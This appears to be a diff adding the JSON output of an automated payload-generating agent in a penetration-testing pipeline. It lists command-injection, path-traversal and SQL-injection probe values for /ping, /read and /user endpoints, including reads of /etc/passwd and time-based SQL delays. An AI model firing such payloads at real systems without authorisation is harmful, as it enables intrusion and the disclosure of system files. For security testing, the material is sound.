@@ -1,0 +1,178 @@
+{
+  "agent": "b_payloads",
+  "round": 1,
+  "timestamp": "2026-12-08T09:24:05.243876+00:00",
+  "data": [
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "; id",
+      "key": "74ebe482de006c9d",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "| id",
+      "key": "76ffce095e0c09da",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "; echo PWNED",
+      "key": "a9e8c50708fa5afa",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "$(id)",
+      "key": "3724895ea3db7d63",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "127.0.0.1;id",
+      "key": "c9ff7767f9a39de2",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "127.0.0.1|whoami",
+      "key": "e8d5409c23daf1f5",
+      "round": 1
+    },
+    {
+      "finding_id": "command_injection_ping_handler",
+      "vuln": "command_injection",
+      "endpoint": "/ping",
+      "param": "host",
+      "value": "127.0.0.1`uname -a`",
+      "key": "d8ec34cf6e14e9ac",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "/etc/passwd",
+      "key": "747976ffab566f8d",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "../../etc/passwd",
+      "key": "f5b247b58d737398",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "/etc/hostname",
+      "key": "2cdec8437f9ef884",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "../etc/passwd",
+      "key": "8d85f7597759917d",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "..%2f..%2fetc%2fpasswd",
+      "key": "4c31f49639508953",
+      "round": 1
+    },
+    {
+      "finding_id": "path_traversal_read_handler",
+      "vuln": "path_traversal",
+      "endpoint": "/read",
+      "param": "file",
+      "value": "....//....//etc/passwd",
+      "key": "364410970e290657",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "1 OR 1=1",
+      "key": "dc64c0f25eef556a",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "0 OR 1=1",
+      "key": "89b81982049f6819",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "1 OR 1=1 --",
+      "key": "48efaf3a61293de3",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "1' OR '1'='1",
+      "key": "7a69dbe1948531f2",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "1 UNION SELECT NULL--",
+      "key": "08b5e53fef5fe243",
+      "round": 1
+    },
+    {
+      "finding_id": "sql_injection_user_handler",
+      "vuln": "sql_injection",
+      "endpoint": "/user",
+      "param": "id",
+      "value": "1; WAITFOR DELAY '0:0:5'--",
+      "key": "f51f14326177a0f7",
+      "round": 1
+    }
+  ]
+}
